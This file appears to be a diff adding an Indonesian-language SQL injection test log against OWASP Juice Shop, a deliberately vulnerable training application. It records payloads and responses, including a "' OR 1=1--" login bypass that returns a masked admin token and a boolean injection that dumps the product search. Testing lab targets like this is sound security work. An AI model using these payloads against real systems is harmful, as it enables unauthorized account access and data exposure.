@@ -1,0 +1,57 @@
+=== P-01: Single quote pada POST /rest/user/login ===
+Payload: {"email":"'","password":"uji"}
+HTTP Status: 500
+Response (ringkas):
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>Error</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margi
+
+=== P-02: Boolean-based bypass pada POST /rest/user/login ===
+Payload: {"email":"' OR 1=1--","password":"asal"}
+HTTP Status: 200
+Response (token disamarkan):
+{
+  "authentication": {
+    "token": "eyJ0eXAiOiJK...UAc1lM",
+    "bid": 1,
+    "umail": "admin@juice-sh.op"
+  }
+}
+
+=== P-03: Single quote pada GET /rest/products/search?q=' ===
+HTTP Status: 200
+Response (ringkas):
+{"status":"success","data":[]}
+
+=== P-04: Boolean-based pada GET /rest/products/search ===
+Normal search 'qwert' -> HTTP 200, jumlah produk=0
+Payload search "qwert')) OR 1=1--" -> HTTP 200, jumlah produk=56
